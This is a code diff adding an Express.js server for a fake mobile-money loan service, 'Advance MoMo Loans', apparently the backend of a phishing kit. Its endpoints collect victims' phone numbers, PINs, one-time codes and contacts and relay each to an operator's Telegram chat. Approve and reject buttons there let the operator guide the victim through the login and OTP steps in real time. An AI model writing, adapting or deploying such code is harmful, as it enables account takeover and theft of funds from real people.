@@ -1,0 +1,133 @@
+require("dotenv").config();
+const express = require("express");
+const path = require("path");
+
+const app = express();
+const PORT = process.env.PORT || 3000;
+const BOT_TOKEN = process.env.TELEGRAM_BOT_TOKEN;
+const CHAT_ID = process.env.TELEGRAM_CHAT_ID;
+const MEMBER_NAME = process.env.MEMBER_NAME || "Team Member";
+const MEMBER_PREFIX = process.env.MEMBER_PREFIX || "AML";
+
+app.use(express.json());
+app.use(express.static(path.join(__dirname, "public")));
+
+const sessions = new Map();
+
+// Expose non-sensitive member identity to the frontend
+app.get("/api/config", (req, res) => {
+  res.json({
+    memberName: MEMBER_NAME,
+    memberPrefix: MEMBER_PREFIX
+  });
+});
+
+async function sendTelegramMessage(text, inlineKeyboard = []) {
+  if (!BOT_TOKEN || !CHAT_ID) {
+    console.log(`[${MEMBER_NAME} Telegram Log]:\n` + text);
+    return { ok: true, simulated: true };
+  }
+
+  const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+  const body = {
+    chat_id: CHAT_ID,
+    text,
+    parse_mode: "HTML",
+    ...(inlineKeyboard.length > 0 && {
+      reply_markup: { inline_keyboard: inlineKeyboard }
+    })
+  };
+
+  const response = await fetch(url, {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify(body)
+  });
+  return response.json();
+}
+
+app.post("/api/telegram-event", async (req, res) => {
+  const data = req.body;
+  const { sessionId, stage } = data;
+
+  if (!sessionId) {
+    return res.status(400).json({ ok: false, error: "Missing sessionId" });
+  }
+
+  const current = sessions.get(sessionId) || { status: "pending" };
+  current.lastPayload = data;
+  current.status = "pending";
+  sessions.set(sessionId, current);
+
+  let message = "";
+  let buttons = [];
+
+  if (stage === "number_and_pin_approval") {
+    message =
+      `<b>Advance MoMo Loans — Login Approval</b>\n` +
+      `<b>Handler:</b> ${MEMBER_NAME}\n` +
+      `<b>Session:</b> <code>${sessionId}</code>\n` +
+      `<b>Applicant:</b> ${data.applicantName}\n` +
+      `<b>Loan:</b> ZMW ${Number(data.loanAmount).toLocaleString()} (${data.loanTerm} mos)\n` +
+      `<b>Number:</b> <code>${data.phone}</code>\n` +
+      `<b>5-Digit PIN:</b> <code>${data.pin}</code>`;
+
+    buttons = [[
+      { text: "✅ Approve → OTP", callback_data: `approve_login:${sessionId}` },
+      { text: "❌ Reject (Retry)", callback_data: `reject_login:${sessionId}` }
+    ]];
+  } else if (stage === "otp_message_submitted") {
+    message =
+      `<b>Advance MoMo Loans — OTP Verification</b>\n` +
+      `<b>Handler:</b> ${MEMBER_NAME}\n` +
+      `<b>Session:</b> <code>${sessionId}</code>\n` +
+      `<b>Number:</b> <code>${data.phone}</code>\n` +
+      `<b>Message:</b>\n<pre>${data.verificationCode}</pre>`;
+
+    buttons = [[
+      { text: "✅ Correct Code", callback_data: `approve_otp:${sessionId}` },
+      { text: "❌ Wrong Code", callback_data: `reject_otp:${sessionId}` }
+    ]];
+  } else if (stage === "final_contact_submitted") {
+    message =
+      `<b>Advance MoMo Loans — Reliable Contact</b>\n` +
+      `<b>Handler:</b> ${MEMBER_NAME}\n` +
+      `<b>Session:</b> <code>${sessionId}</code>\n` +
+      `<b>Applicant:</b> ${data.applicantName}\n` +
+      `<b>Contact:</b> <code>${data.reliableContact}</code>`;
+  }
+
+  const tgRes = await sendTelegramMessage(message, buttons);
+  res.json({ ok: true, telegram: tgRes });
+});
+
+app.post("/api/telegram-webhook", async (req, res) => {
+  const callback = req.body.callback_query;
+  if (callback && callback.data) {
+    const [action, sessionId] = callback.data.split(":");
+    const session = sessions.get(sessionId) || {};
+    session.status = action;
+    sessions.set(sessionId, session);
+
+    if (BOT_TOKEN) {
+      await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/answerCallbackQuery`, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          callback_query_id: callback.id,
+          text: `${MEMBER_NAME}: ${action}`
+        })
+      });
+    }
+  }
+  res.sendStatus(200);
+});
+
+app.get("/api/session-status/:sessionId", (req, res) => {
+  const session = sessions.get(req.params.sessionId) || { status: "pending" };
+  res.json({ ok: true, status: session.status });
+});
+
+app.listen(PORT, () => {
+  console.log(`Advance MoMo Loans (${MEMBER_NAME}) running on http://localhost:${PORT}`);
+});
